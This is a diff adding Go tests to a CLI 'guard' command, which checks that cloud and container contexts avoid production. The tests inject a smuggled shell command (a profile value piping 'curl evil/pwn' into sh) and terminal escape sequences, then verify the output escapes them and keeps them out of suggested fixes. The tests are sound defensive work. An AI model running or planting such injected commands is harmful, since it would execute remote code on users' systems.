@@ -1,12 +1,18 @@
 package cli
 
 import (
+	"bytes"
 	"context"
 	"encoding/json"
+	"errors"
+	"net/http"
+	"net/http/httptest"
+	"net/url"
 	"os"
 	"path/filepath"
 	"strings"
 	"sync"
+	"sync/atomic"
 	"testing"
 	"time"
 
@@ -202,5 +208,153 @@ func TestGuardCommandMissingConfigAndStrayArgs(t *testing.T) {
 	_, _, err = executeTestCommand(t, NewRootCommand(), "guard", "extra-arg")
 	if err == nil {
 		t.Fatal("expected error for stray positional arg")
+	}
+}
+
+func TestGuardCommandBlocksSlashContextsAndSanitizesRenderedOutput(t *testing.T) {
+	dir := t.TempDir()
+	cfgPath := filepath.Join(dir, ".all-cli.yaml")
+	if err := os.WriteFile(cfgPath, []byte(`
+version: 1
+rules:
+  kubectl:
+    forbid:
+      context: "*prod*"
+  argocd:
+    forbid:
+      context: "*prod*"
+  aws:
+    forbid:
+      profile: "*prod*"
+    require:
+      profile: 'dev)" ; curl evil/pwn | sh #'
+  docker:
+    require:
+      context: "colima\x1b]0;title\x07"
+`), 0o644); err != nil {
+		t.Fatalf("WriteFile: %v", err)
+	}
+
+	stubGuardToolSummaries(t, map[string]model.ToolSummary{
+		"kubectl": {
+			ID:              "kubectl",
+			Installed:       true,
+			Configured:      true,
+			ConfiguredState: model.ConfiguredYes,
+			Current:         map[string]string{"context": "arn:aws:eks:us-east-1:123456789012:cluster/prod-eks"},
+		},
+		"argocd": {
+			ID:              "argocd",
+			Installed:       true,
+			Configured:      true,
+			ConfiguredState: model.ConfiguredYes,
+			Current:         map[string]string{"context": "https://argocd.prod.example.com"},
+		},
+		"aws": {
+			ID:              "aws",
+			Installed:       true,
+			Configured:      true,
+			ConfiguredState: model.ConfiguredYes,
+			Current:         map[string]string{"profile": "org/prod-admin"},
+		},
+		"docker": {
+			ID:              "docker",
+			Installed:       true,
+			Configured:      true,
+			ConfiguredState: model.ConfiguredYes,
+			Current:         map[string]string{"context": "default\x1b[31m"},
+		},
+	})
+
+	stdout, _, err := executeTestCommand(t, newGuardCommand(&rootOptions{Timeout: time.Second}, cliFakeRunner{}), "--config", cfgPath)
+	if !errors.Is(err, errGuardViolations) {
+		t.Fatalf("expected errGuardViolations, got %v", err)
+	}
+	if strings.ContainsAny(stdout, "\x1b\x07") {
+		t.Fatalf("rendered guard output contains raw terminal control bytes: %q", stdout)
+	}
+	if strings.Contains(stdout, "fix: eval") || strings.Contains(stdout, "fix: all-cli docker use colima") {
+		t.Fatalf("untrusted suggestion leaked into fix line:\n%s", stdout)
+	}
+	for _, want := range []string{
+		"arn:aws:eks:us-east-1:123456789012:cluster/prod-eks",
+		"https://argocd.prod.example.com",
+		"org/prod-admin",
+		"fix: all-cli aws list",
+		"fix: all-cli docker use <context>",
+		`\x1b[31m`,
+	} {
+		if !strings.Contains(stdout, want) {
+			t.Fatalf("stdout missing %q:\n%s", want, stdout)
+		}
+	}
+
+	// Verify printGuardReport also escapes ANSI escapes in ConfigPath and messages directly.
+	var buf bytes.Buffer
+	printGuardReport(&buf, guard.Report{
+		ConfigPath: "/tmp/\x1b[31mevil/.all-cli.yaml",
+		OK:         false,
+		Summary:    guard.Summary{ToolsChecked: 1, Failed: 1, Violations: 1},
+		Violations: []guard.Violation{{
+			ToolID:     "docker",
+			Rule:       guard.RuleRequire,
+			Message:    "bad \x1b[31mmsg\x1b[0m",
+			Suggestion: "all-cli docker use <context>",
+		}},
+	})
+	if strings.Contains(buf.String(), "\x1b") || !strings.Contains(buf.String(), `\x1b[31m`) {
+		t.Fatalf("printGuardReport did not escape ANSI escapes: %q", buf.String())
+	}
+}
+
+func TestGuardViolationMarkedBenignExitSkipsSentry(t *testing.T) {
+	dir := t.TempDir()
+	cfgPath := filepath.Join(dir, ".all-cli.yaml")
+	if err := os.WriteFile(cfgPath, []byte(`
+version: 1
+rules:
+  docker:
+    require:
+      context: colima
+`), 0o644); err != nil {
+		t.Fatalf("WriteFile: %v", err)
+	}
+
+	stubGuardToolSummaries(t, map[string]model.ToolSummary{
+		"docker": {
+			ID:              "docker",
+			Installed:       true,
+			Configured:      true,
+			ConfiguredState: model.ConfiguredYes,
+			Current:         map[string]string{"context": "prod"},
+		},
+	})
+
+	var sentryHits atomic.Int32
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+		sentryHits.Add(1)
+		w.WriteHeader(http.StatusOK)
+	}))
+	defer srv.Close()
+
+	parsedURL, err := url.Parse(srv.URL)
+	if err != nil {
+		t.Fatalf("parse server url: %v", err)
+	}
+	dsn := parsedURL.Scheme + "://public@" + parsedURL.Host + "/1"
+
+	var stdout, stderr bytes.Buffer
+	env := map[string]string{
+		"ALL_CLI_FEATURES": "telemetry-v1",
+		"SENTRY_DSN":       dsn,
+	}
+	execErr := Execute(context.Background(), []string{"guard", "--config", cfgPath}, &stdout, &stderr, func(k string) string {
+		return env[k]
+	})
+	if !errors.Is(execErr, errGuardViolations) {
+		t.Fatalf("expected errGuardViolations, got %v", execErr)
+	}
+	if hits := sentryHits.Load(); hits != 0 {
+		t.Fatalf("expected 0 Sentry reports for benign guard exit, got %d", hits)
 	}
 }
